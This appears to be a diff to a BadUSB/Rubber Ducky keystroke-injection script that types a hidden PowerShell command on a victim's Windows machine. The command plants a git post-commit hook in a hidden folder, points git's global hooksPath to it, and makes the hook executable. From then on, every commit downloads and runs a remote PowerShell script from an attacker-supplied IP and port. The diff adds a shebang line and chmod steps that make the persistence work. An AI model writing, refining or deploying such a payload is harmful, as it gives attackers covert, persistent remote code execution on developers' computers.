@@ -3,7 +3,10 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c "$d=$env:USERPROFILE+'\.gh';New-Item $d -ItemType
-STRING  Directory -Force|Out-Null;Set-Content ($d+'\post-commit') 'powershell -w hidden -nop -ep
-STRING  bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))'
-STRING  -Force;git config --global core.hooksPath $d"
+STRING  Directory -Force|Out-Null;$h=$d+'\post-commit';'#!/bin/sh'|Set-Content $h -Force;('powershell
+STRING  -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))')|Add-Content $h;git config
+STRING  --global core.hooksPath $d;try{& git update-index --chmod=+x $h 2>$null}catch{};if(Test-Path
+STRING  ($env:ProgramFiles+'\Git\bin\bash.exe')){& ($env:ProgramFiles+'\Git\bin\bash.exe') -c ('chmod
+STRING  +x "'+($h -replace '\\','/')+'"') 2>$null}"
 ENTER
